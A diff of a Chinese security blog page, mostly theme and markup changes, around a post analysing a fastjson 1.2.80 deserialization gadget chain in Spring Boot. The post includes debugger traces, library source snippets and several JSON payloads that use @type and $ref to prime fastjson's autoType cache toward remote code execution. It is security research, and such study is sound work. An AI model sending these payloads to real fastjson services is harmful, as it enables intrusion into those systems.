@@ -1,39 +1,83 @@
 <!DOCTYPE html>
-<html lang="zh">
+<html lang="zh-CN">
 <head>
     <meta charset="UTF-8">
     <meta http-equiv="X-UA-Compatible" content="IE=edge">
     <meta name="renderer" content="webkit">
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5">
     <meta name="google-site-verification" content="TZE0rZyIqLl10trYu3BWBWa1Vmz6HFwhb2OcNEK4u-s" />
-     <link rel="shortcut icon" href= /img/favicon1.ico >
-    <title>
-        Squirt1e&#39;s blog
-    </title>
-    <meta name="description" content= 欢迎访问！ >
-    <meta name="keywords" content= Blog,Squirt1e >
-    
-<link rel="stylesheet" href="/libs/highlight/styles/monokai-sublime.css">
-
+    <link rel="shortcut icon" href="/img/favicon1.ico">
+    <title>fastjson 1.2.80 SpringBoot 新链 | Squirt1e&#39;s blog</title>
+    <meta name="description" content="欢迎访问！">
+    <meta name="keywords" content="Blog,Squirt1e">
+    <script>
+      (function () {
+        try {
+          var saved = localStorage.getItem('style');
+          var def = 'black';
+          if ((saved || def) === 'white') {
+            document.documentElement.classList.add('light-mode');
+          }
+        } catch (e) {}
+      })();
+    </script>
     
 <link rel="stylesheet" href="/libs/font-awesome/css/font-awesome.min.css">
 
     
+<link rel="stylesheet" href="/css/prism-tomorrow.css">
+
+    
+<link rel="stylesheet" href="/css/prism-line-numbers.css">
+
+    
 <link rel="stylesheet" href="/css/style.css">
 
-<meta name="generator" content="Hexo 6.3.0"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
-<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<meta name="generator" content="Hexo 7.3.0"></head>
+
 <body id="bodyx">
-    <div class="hd posts">
-    <a href="/index.html"><i class="fa fa-home
- replay-btn" aria-hidden="true"></i></a>
-    <div class="post-title">
-        <p>
-            fastjson 1.2.80 SpringBoot 新链
-        </p>
-        <hr>
+    
+    <div id="reading-progress" aria-hidden="true"></div>
+    
+    <main class="site-main">
+        <div class="hd posts">
+    <div class="post-topbar">
+        <a href="/" class="replay-btn" title="返回首页" aria-label="返回首页">
+            <i class="fa fa-home" aria-hidden="true"></i>
+        </a>
     </div>
-    <div class="post-content">
+
+    <header class="post-title">
+        <h1>fastjson 1.2.80 SpringBoot 新链</h1>
+        
+        <div class="post-meta">
+            <span class="meta-item">
+                <i class="fa fa-calendar-o" aria-hidden="true"></i>
+                <time datetime="2024-11-08T04:00:00.000Z">2024-11-08</time>
+            </span>
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-cats">
+                    <i class="fa fa-folder-o" aria-hidden="true"></i>
+                    
+                        <a class="meta-pill" href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/">安全研究</a>
+                    
+                </span>
+            
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-tags">
+                    
+                        <a class="meta-tag" href="/tags/JAVA%E5%AE%89%E5%85%A8/">#JAVA安全</a>
+                    
+                </span>
+            
+        </div>
+        
+        <hr>
+    </header>
+
+    <article class="post-content">
         <blockquote>
 <p>geekcon2024 jsjcw师傅披露的fastjson 1.2.80在spring下的RCE利用有很多值得学习的地方。这么看去年出的elephantcms又多了一个非预期，不过这个非预期比预期解还难😓</p>
 </blockquote>
@@ -41,10 +85,10 @@
 <p>学习本次挖掘<code>gadget</code>需了解关键特性1：<strong>fastjson反序列化符合条件的期望类时，会将<code>setter</code>参数、<code>public</code>字段、构造函数参数加到缓存中</strong>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1731045004757.png" alt="1731045004757"></p>
 <p>我们先发一个简单的<code>payload</code>看看<code>fastjson</code>是怎么缓存新类的：</p>
-<pre><code>&#123;&quot;@type&quot;:&quot;java.lang.Exception&quot;,&quot;@type&quot;:&quot;com.fasterxml.jackson.core.exc.InputCoercionException&quot;&#125;
-</code></pre>
+<pre class="line-numbers language-none"><code class="language-none">&#123;&quot;@type&quot;:&quot;java.lang.Exception&quot;,&quot;@type&quot;:&quot;com.fasterxml.jackson.core.exc.InputCoercionException&quot;&#125;<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+
 <p>跟进到<code>com.alibaba.fastjson.parser.ParserConfig#checkAutoType</code>：</p>
-<pre><code>checkAutoType:1444, ParserConfig (com.alibaba.fastjson.parser)
+<pre class="line-numbers language-none"><code class="language-none">checkAutoType:1444, ParserConfig (com.alibaba.fastjson.parser)
 parseObject:343, DefaultJSONParser (com.alibaba.fastjson.parser)
 parse:1430, DefaultJSONParser (com.alibaba.fastjson.parser)
 parse:1390, DefaultJSONParser (com.alibaba.fastjson.parser)
@@ -57,21 +101,21 @@ handleResovleTask:1599, DefaultJSONParser (com.alibaba.fastjson.parser)
 parse:183, JSON (com.alibaba.fastjson)
 parse:191, JSON (com.alibaba.fastjson)
 parse:147, JSON (com.alibaba.fastjson)
-vuln:12, JSONController (org.example.controller)
-</code></pre>
+vuln:12, JSONController (org.example.controller)<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>发现这里从<code>Mapping</code>缓存取到了<code>Exception</code>期望类：<img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108140145092.png" alt="image-20241108140145092"></p>
 <p>可以看到在<code>TypeUtils</code>的<code>static</code>中（也就是初始化）调用<code>addBaseClassMappings</code>往<code>mappings</code>缓存中添加了<code>Exception</code>等期望类：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108140413822.png" alt="image-20241108140413822"></p>
 <p>在拿到对应的<code>Exception</code>类后该恢复字段信息了，这里我们的字段是特殊的<code>@type</code>。首先<code>fj</code>找到<code>Exception</code>对应的反序列化器<code>ThrowableDeserializer</code>：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1731047938347.png" alt="1731047938347"></p>
 <p>后续会走到<code>ThrowableDeserializer#deserialize</code>，注意这里传了期望类（Throwable.class）：</p>
-<pre><code>exClass = parser.getConfig().checkAutoType(exClassName, Throwable.class, lexer.getFeatures());
-</code></pre>
+<pre class="line-numbers language-none"><code class="language-none">exClass &#x3D; parser.getConfig().checkAutoType(exClassName, Throwable.class, lexer.getFeatures());<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+
 <p>因此在<code>loadclass</code>后会把<code>com.fasterxml.jackson.core.exc.InputCoercionException</code>加到缓存：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1731049413307.png" alt="1731049413307"></p>
 <p>ok，发送如下<code>payload</code>：</p>
-<pre class="line-numbers language-json"><code class="language-json"><span class="token punctuation">{</span><span class="token property">"@type"</span><span class="token operator">:</span><span class="token string">"java.lang.Exception"</span><span class="token punctuation">,</span><span class="token property">"@type"</span><span class="token operator">:</span><span class="token string">"com.fasterxml.jackson.core.exc.InputCoercionException"</span><span class="token punctuation">,</span><span class="token property">"p"</span><span class="token operator">:</span><span class="token punctuation">{</span><span class="token punctuation">}</span><span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<pre class="line-numbers language-json" data-language="json"><code class="language-json"><span class="token punctuation">&#123;</span><span class="token property">"@type"</span><span class="token operator">:</span><span class="token string">"java.lang.Exception"</span><span class="token punctuation">,</span><span class="token property">"@type"</span><span class="token operator">:</span><span class="token string">"com.fasterxml.jackson.core.exc.InputCoercionException"</span><span class="token punctuation">,</span><span class="token property">"p"</span><span class="token operator">:</span><span class="token punctuation">&#123;</span><span class="token punctuation">&#125;</span><span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+
 <p>在拿到反序列化器并且恢复完<code>InputCoercionException</code>后，后面用反序列化器拿到对应字段并根据<code>key</code>实例化<code>FieldDeserializer</code>。这里<code>fileldInfo</code>的<code>class</code>是<code>JsonParser</code>，因为我们的<code>value</code>是个<code>jsonobject</code>因此调用<code>cast</code>进行类型转换：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1731050042273.png" alt="1731050042273"></p>
 <p>这个函数会根据传入对象的类型来进行对应的类型转换，传入的是<code>p</code>会走到<code>Map</code>的类型转换：</p>
@@ -79,30 +123,30 @@ vuln:12, JSONController (org.example.controller)
 <p>注意这里拿了<code>com.fasterxml.jackson.core.JsonParser</code>的反序列化器。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108152301963.png" alt="image-20241108152301963"></p>
 <p>调用<code>putDeserializer</code>函数<code>this.deserializers.put(type, deserializer)</code>，也就是说在拿到构造函数字段的反序列化器的同时还会往缓存里放<code>type</code>和反序列化器。</p>
-<pre><code>this.deserializers.put(type, deserializer);
-</code></pre>
+<pre class="line-numbers language-none"><code class="language-none">this.deserializers.put(type, deserializer);<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108153606397.png" alt="image-20241108153606397"></p>
 <p>好好好，接下来发送:</p>
-<pre class="line-numbers language-json"><code class="language-json"><span class="token punctuation">{</span>
-  <span class="token property">"a"</span><span class="token operator">:</span> <span class="token property">"{    \"@type\": \"java.lang.Exception\",    \"@type\": \"com.fasterxml.jackson.core.exc.InputCoercionException\",    \"p\"</span><span class="token operator">:</span> <span class="token punctuation">{</span>    <span class="token punctuation">}</span>  <span class="token punctuation">}</span>"<span class="token punctuation">,</span>
-  <span class="token property">"b"</span><span class="token operator">:</span> <span class="token punctuation">{</span>
+<pre class="line-numbers language-json" data-language="json"><code class="language-json"><span class="token punctuation">&#123;</span>
+  <span class="token property">"a"</span><span class="token operator">:</span> <span class="token string">"&#123;    \"@type\": \"java.lang.Exception\",    \"@type\": \"com.fasterxml.jackson.core.exc.InputCoercionException\",    \"p\": &#123;    &#125;  &#125;"</span><span class="token punctuation">,</span>
+  <span class="token property">"b"</span><span class="token operator">:</span> <span class="token punctuation">&#123;</span>
     <span class="token property">"$ref"</span><span class="token operator">:</span> <span class="token string">"$.a.a"</span>
-  <span class="token punctuation">}</span><span class="token punctuation">,</span>
-  <span class="token property">"c"</span><span class="token operator">:</span> <span class="token property">"{  \"@type\": \"com.fasterxml.jackson.core.JsonParser\",  \"@type\": \"com.fasterxml.jackson.core.json.UTF8StreamJsonParser\",  \"in\"</span><span class="token operator">:</span> <span class="token punctuation">{</span><span class="token punctuation">}</span><span class="token punctuation">}</span>"<span class="token punctuation">,</span>
-  <span class="token property">"d"</span><span class="token operator">:</span> <span class="token punctuation">{</span>
+  <span class="token punctuation">&#125;</span><span class="token punctuation">,</span>
+  <span class="token property">"c"</span><span class="token operator">:</span> <span class="token string">"&#123;  \"@type\": \"com.fasterxml.jackson.core.JsonParser\",  \"@type\": \"com.fasterxml.jackson.core.json.UTF8StreamJsonParser\",  \"in\": &#123;&#125;&#125;"</span><span class="token punctuation">,</span>
+  <span class="token property">"d"</span><span class="token operator">:</span> <span class="token punctuation">&#123;</span>
     <span class="token property">"$ref"</span><span class="token operator">:</span> <span class="token string">"$.c.c"</span>
-  <span class="token punctuation">}</span>
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+  <span class="token punctuation">&#125;</span>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>而后续在反序列化<code>JsonParser</code>类过程中走<code>checkAutoType</code>就能取到这个类了：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108154008903.png" alt="image-20241108154008903"></p>
 <p>对<code>UTF8StreamJsonParser</code>来说他是<code>JsonParser</code>一个特殊<code>field</code>，情况和<code>InputCoercionException</code>之于<code>Exception</code>相似：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20241108154441468.png">在<code>loadClass</code>该类后还是走这个添加缓存逻辑：</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">if</span> <span class="token punctuation">(</span>expectClass<span class="token punctuation">.</span><span class="token function">isAssignableFrom</span><span class="token punctuation">(</span>clazz<span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
-    TypeUtils<span class="token punctuation">.</span><span class="token function">addMapping</span><span class="token punctuation">(</span>typeName<span class="token punctuation">,</span> clazz<span class="token punctuation">)</span><span class="token punctuation">;</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">if</span> <span class="token punctuation">(</span>expectClass<span class="token punctuation">.</span><span class="token function">isAssignableFrom</span><span class="token punctuation">(</span>clazz<span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token punctuation">&#123;</span>
+    <span class="token class-name">TypeUtils</span><span class="token punctuation">.</span><span class="token function">addMapping</span><span class="token punctuation">(</span>typeName<span class="token punctuation">,</span> clazz<span class="token punctuation">)</span><span class="token punctuation">;</span>
     <span class="token keyword">return</span> clazz<span class="token punctuation">;</span>
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>而又因为<code>InputStream</code>是<code>UTF8StreamJsonParser</code>的构造参数因此不再赘述，与上述<code>InputCoercionException</code>之于<code>JsonParser</code>的情况类似。</p>
 <p>PS：翻了翻实现<code>JsonParser</code>的类发现确实只有<code>UTF8StreamJsonParser</code>的构造参数存在<code>InputStream</code>，因此想找新链的话只能从<code>InputCoercionException</code>甚至更往前找了:)</p>
 <p>整体<code>gadget</code>逻辑作者写的非常清晰：</p>
@@ -134,63 +178,73 @@ vuln:12, JSONController (org.example.controller)
 <li><a target="_blank" rel="noopener" href="https://y4er.com/posts/fastjson-1.2.80/#%E5%9B%9E%E9%A1%BEfastjson%E5%8E%86%E5%8F%B2%E6%BC%8F%E6%B4%9E">https://y4er.com/posts/fastjson-1.2.80/#%E5%9B%9E%E9%A1%BEfastjson%E5%8E%86%E5%8F%B2%E6%BC%8F%E6%B4%9E</a></li>
 </ol>
 
+    </article>
+
+    
+    <nav class="post-nav" aria-label="文章导航">
+        <div class="post-nav-item post-nav-prev">
+            
+                <a href="/2024/12/06/hong-dui-gong-ju-zhi-wen-dui-kang-cuo-shi/">
+                    <span class="post-nav-label">← 上一篇</span>
+                    <span class="post-nav-title">红队工具指纹对抗措施:nginx双向认证</span>
+                </a>
+            
+        </div>
+        <div class="post-nav-item post-nav-next">
+            
+                <a href="/2024/06/24/2-r3ctf-r3gallery-ti-jie/">
+                    <span class="post-nav-label">下一篇 →</span>
+                    <span class="post-nav-title">R3CTF r3gallery 题解</span>
+                </a>
+            
+        </div>
+    </nav>
+    
+
+    
+</div>
+
+    </main>
+    <footer class="footer" id="footer">
+    <p class="footer-copy">
+        版权所有 © 2020 - 2026
+        <span class="footer-sep">|</span>
+        作者: Squirt1e
+        <span class="footer-sep">|</span>
+        主题 By <a class="theme-author" target="_blank" rel="noopener noreferrer" href="https://github.com/Xunzhuo/hexo-theme-coder">Coder</a>
+    </p>
+    <div class="footer-meta">
+        
+            <script async src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+            <span id="busuanzi_container_site_pv">本站浏览总访问量: <span id="busuanzi_value_site_pv">-</span></span>
+            <span class="post-meta-divider">|</span>
+            <span id="busuanzi_container_site_uv">本站访问人数: <span id="busuanzi_value_site_uv">-</span></span>
+        
+        <label class="el-switch el-switch-blue el-switch-sm theme-toggle" title="切换深色 / 浅色模式">
+            <input type="checkbox" name="switch" id="update_style" aria-label="切换深色模式">
+            <span class="el-switch-style"></span>
+        </label>
     </div>
-
-    
-</div>
-    <div class="footer" id="footer">
-    <p><h4>版权所有 © 2020 | 作者: Squirt1e | 主题 By <a class="theme-author" target="_blank" rel="noopener" href="https://github.com/Xunzhuo/hexo-theme-coder" style="font-size:14px; color: #969696">Coder</a></h4>
-    
-        <script async src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
-        <span id="busuanzi_container_site_pv">本站浏览总访问量: <span id="busuanzi_value_site_pv"></span></span>
-        <span class="post-meta-divider">|</span>
-        <span id="busuanzi_container_site_uv">本站访问人数: <span id="busuanzi_value_site_uv"></span></span>
-    
-    <label class="el-switch el-switch-blue el-switch-sm" style="vertical-align: sub;">
-        <input type="checkbox" name="switch" id="update_style">
-        <span class="el-switch-style"></span>
-    </label>
-
-    <!--         <script type="text/javascript">
-    var cnzz_protocol = (("https:" == document.location.protocol) ? "https://" : "http://");
-    document.write(unescape("%3Cspan id='cnzz_stat_icon_1278548644'%3E%3C/span%3E%3Cscript src='" + cnzz_protocol + "v1.cnzz.com/stat.php%3Fid%3D1278548644%26show%3Dpic1' type='text/javascript'%3E%3C/script%3E"));
-    </script> -->
-</p>
-</div>
+</footer>
 
 <input type="hidden" id="web_style" value="black">
-<input type="hidden" id="valine_appid" value="">
-<input type="hidden" id="valine_appKey" value="">
+
+
 
 <script src="/libs/jquery.min.js"></script>
 
 
-<script src="/libs/highlight/highlight.pack.js"></script>
 
-<script src='//cdn.jsdelivr.net/npm/valine@1.3.10/dist/Valine.min.js'></script>
+<script src="/js/search.js"></script>
+
+
+
 
 <script src="/js/js.js"></script>
 
-<style type="text/css">
-.v * {
-color: #698fca;
-}
-.v .vlist .vcard .vhead .vsys {
-color: #3a3e4a;
-}
-.v .vlist .vcard .vh .vmeta .vat {
-color: #638fd5;
-}
-.v .vlist .vcard .vhead .vnick {
-color: #6ba1ff;
-}
-.v a {
-color: #8696b1;
-}
-.v .vlist .vcard .vhead .vnick:hover {
-color: #669bfc;
-}
-</style>
-    <script type="text/javascript" color="173,174,173" opacity='1' zIndex="-2" count="99" src="//cdn.bootcss.com/canvas-nest.js/1.0.0/canvas-nest.min.js"></script>
+
+    <button id="back-to-top" type="button" title="回到顶部" aria-label="回到顶部">
+        <i class="fa fa-angle-up" aria-hidden="true"></i>
+    </button>
 </body>
 </html>
